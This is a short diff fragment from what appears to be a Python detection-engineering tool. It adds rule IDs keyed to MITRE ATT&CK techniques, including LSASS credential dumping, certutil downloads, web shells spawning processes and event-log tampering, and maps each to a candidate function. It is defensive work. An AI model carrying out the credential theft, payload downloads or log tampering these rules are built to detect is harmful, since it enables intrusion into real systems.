     "MAP-T1547.001-REGISTRY-RUN-KEY": _registry_candidate,
     "MAP-T1566.002-LINK-THEN-DNS": _domain_candidate,
@@ -581,6 +990,12 @@ _TEMPLATES = {
     "MAP-T1098.003-CLOUD-ROLE-ASSIGNED": _cloud_role_candidate,
     **{rule_id: _command_line_candidate for rule_id in _CMD_SPECS},
     "EP-T1003.001-DUMP-COMMAND": _lsass_dump_candidate,
+    "EP-T1105-CERTUTIL-DOWNLOAD-IN-COMMAND": _certutil_in_command_candidate,
+    "EP-T1003.001-LSASS-DUMP-FILE": _lsass_dump_file_candidate,
+    "EP-T1036.005-OS-PROCESS-NAME-OUTSIDE-WINDOWS": _masquerade_candidate,
+    "EP-T1505.003-WEB-SERVER-SPAWNS-SHELL": _web_shell_candidate,
+    **{rule_id: _security_candidate for rule_id in _SEC_SPECS},
+    "EP-T1562.002-EVENTLOG-REGISTRY": _eventlog_registry_candidate,
 }
 
 
